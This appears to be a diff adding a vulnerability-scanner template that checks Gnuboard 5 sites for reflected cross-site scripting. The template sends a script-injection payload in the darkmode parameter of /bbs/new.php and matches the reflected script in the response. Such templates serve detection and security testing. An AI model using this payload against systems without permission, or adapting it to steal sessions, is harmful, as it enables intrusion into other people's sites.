@@ -1,0 +1,29 @@
+id: gnuboard5-xss
+info:
+  name: Gnuboard 5 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - gnuboard
+  - gnuboard5
+  - huntr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/bbs/new.php?darkmode=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - header\"><script>alert(document.domain)</script>.css?
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
